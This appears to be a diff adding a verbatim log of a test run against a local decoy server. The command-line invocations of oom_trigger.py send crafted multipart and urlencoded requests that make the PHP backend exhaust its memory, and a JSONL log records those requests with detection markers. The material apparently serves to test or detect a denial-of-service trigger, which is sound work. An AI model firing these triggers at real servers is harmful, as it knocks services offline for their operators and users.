@@ -1,0 +1,16 @@
+# Decoy run, 2026-12-23. Commands and responses, verbatim.
+$ curl -s -o /dev/null -w '%{http_code}' http://127.0.0.1:8084/
+200
+$ oom_trigger.py --url http://127.0.0.1:8084/ --trigger --parts 3
+body 609 bytes, boundary '----p2slab', 3 empty-upload parts at depth 4
+[1/1] 500 Internal Server Error in 0.00s (609 bytes sent)
+  body: <br />
+<b>Fatal error</b>:  Allowed memory size of 134217728 bytes exhausted (tried to allocate 20480 bytes) in <b>Unknown</b> on line <b>0</b><br />
+$ oom_trigger.py --url http://127.0.0.1:8084/ --trigger --urlencoded --huge-name-bytes 2000000
+  body: <br />
+<b>Fatal error</b>:  Allowed memory size of 134217728 bytes exhausted (tried to allocate 20480 bytes) in <b>Unknown</b> on line <b>0</b><br />
+
+# decoy log (JSONL, body_head_b64 elided)
+{"ts": "2026-12-23T09:44:03Z", "method": "GET", "path": "/", "length": null, "content_type": null, "markers": null, "sha256": null}
+{"ts": "2026-12-23T09:44:03Z", "method": "POST", "path": "/", "length": 609, "content_type": "multipart/form-data; boundary=----p2slab", "markers": ["upload_progress", "nested_names", "empty_file_part"], "sha256": "b647e3f3ff9e137666364bd52d29f42a5f2dc651a566e27a8f1428a89f1f217e"}
+{"ts": "2026-12-23T09:44:03Z", "method": "POST", "path": "/", "length": 2000107, "content_type": "application/x-www-form-urlencoded", "markers": ["huge_field_name"], "sha256": "209de5b9e5cf1123da881ac4988918b14b37007cbcd08047df25c165ba077d39"}
